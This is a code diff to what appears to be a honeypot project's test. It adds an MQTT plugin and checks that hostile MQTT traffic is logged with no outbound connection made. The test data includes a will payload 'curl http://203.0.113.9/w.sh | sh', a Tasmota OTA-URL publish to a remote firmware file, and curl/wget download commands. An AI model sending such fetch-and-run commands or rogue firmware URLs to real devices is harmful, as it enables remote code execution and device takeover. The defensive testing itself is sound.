@@ -165,6 +165,7 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                 },
                 {"plugin": "rdp", "listen": loopback},
                 {"plugin": "vnc", "listen": loopback, "settings": {"authentication": "none"}},
+                {"plugin": "mqtt", "listen": loopback},
             ]
         },
         base_dir=tmp_path,
@@ -314,6 +315,22 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
         vnc_writer.close()
         await vnc_writer.wait_closed()
 
+        # MQTT: a will and a message that tell devices to fetch from another host.
+        mqtt_reader, mqtt_writer = await asyncio.open_connection("127.0.0.1", ports["mqtt"]["tcp"])
+        will_topic, will = b"bots/lwt", b"curl http://203.0.113.9/w.sh | sh"
+        body = b"\x00\x04MQTT\x04\x06\x00\x3c\x00\x01x"
+        body += len(will_topic).to_bytes(2, "big") + will_topic
+        body += len(will).to_bytes(2, "big") + will
+        mqtt_writer.write(bytes([0x10, len(body)]) + body)
+        assert await asyncio.wait_for(mqtt_reader.readexactly(4), 5) == b"\x20\x02\x00\x00"
+        topic, payload = b"cmnd/tasmota/OtaUrl", b"http://203.0.113.9/fw.bin"
+        body = len(topic).to_bytes(2, "big") + topic + payload
+        mqtt_writer.write(bytes([0x30, len(body)]) + body + b"\xe0\x00")
+        await mqtt_writer.drain()
+        assert await asyncio.wait_for(mqtt_reader.read(), 5) == b""
+        mqtt_writer.close()
+        await mqtt_writer.wait_closed()
+
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
             query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
@@ -340,3 +357,4 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     commands = {event.data["command"] for event in sink.of_type(EventType.COMMAND_EXECUTED)}
     assert 'CONNECT protocols=RDP (no negotiation) cookie="msts=158400715.15629.0000"' in commands
     assert {"curl http://203.0.113.9/x", "wget http://203.0.113.9/payload"} <= commands
+    assert "PUBLISH cmnd/tasmota/OtaUrl http://203.0.113.9/fw.bin" in commands
